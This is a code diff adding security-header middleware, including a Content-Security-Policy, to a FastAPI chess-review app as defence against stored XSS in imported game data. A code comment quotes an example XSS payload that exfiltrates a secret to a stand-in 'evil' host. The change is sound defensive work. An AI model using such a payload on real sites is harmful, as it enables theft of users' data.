@@ -168,6 +168,47 @@ async def lifespan(app: FastAPI):
 
 
 app = FastAPI(title="mrblunder", version="0.1.0", lifespan=lifespan)
+
+
+# Content-Security-Policy: defence-in-depth for the stored-XSS surface in
+# imported PGN headers (opening_name, opponent_type, move comments — see
+# games.js / review.js escapeHtml call sites). Even if escapeHtml gets
+# forgotten somewhere, a crafted `<img src=x onerror=fetch('http://evil/'+secret)>`
+# payload can't reach an off-origin host because img-src and connect-src
+# are pinned to 'self'.
+#
+# Origins allowed beyond 'self' are exactly the CDN deps the frontend
+# already pulls (see app-shell.html). If a future commit removes one,
+# tighten this list too.
+#
+#   script-src  https://esm.sh             — preact, chessground, chess.js ES modules
+#   style-src   https://unpkg.com          — chessground base CSS
+#               https://fonts.googleapis.com — Google Fonts CSS
+#               'unsafe-inline'            — chessground sets piece transforms via inline style attrs at runtime
+#   font-src    https://fonts.gstatic.com  — actual font files
+_CSP = (
+    "default-src 'self'; "
+    "script-src 'self' https://esm.sh; "
+    "style-src 'self' 'unsafe-inline' https://unpkg.com https://fonts.googleapis.com; "
+    "font-src 'self' data: https://fonts.gstatic.com; "
+    "img-src 'self' data:; "
+    "connect-src 'self'; "
+    "form-action 'self'; "
+    "frame-ancestors 'none'; "
+    "base-uri 'self'"
+)
+
+
+@app.middleware("http")
+async def _security_headers(request, call_next):
+    response = await call_next(request)
+    response.headers.setdefault("Content-Security-Policy", _CSP)
+    response.headers.setdefault("X-Frame-Options", "DENY")
+    response.headers.setdefault("X-Content-Type-Options", "nosniff")
+    response.headers.setdefault("Referrer-Policy", "no-referrer")
+    return response
+
+
 app.include_router(games_router, prefix="/api/games", tags=["games"])
 app.include_router(profile_router, prefix="/api/profile", tags=["profile"])
 app.include_router(ingest_router, prefix="/api/ingest", tags=["ingest"])
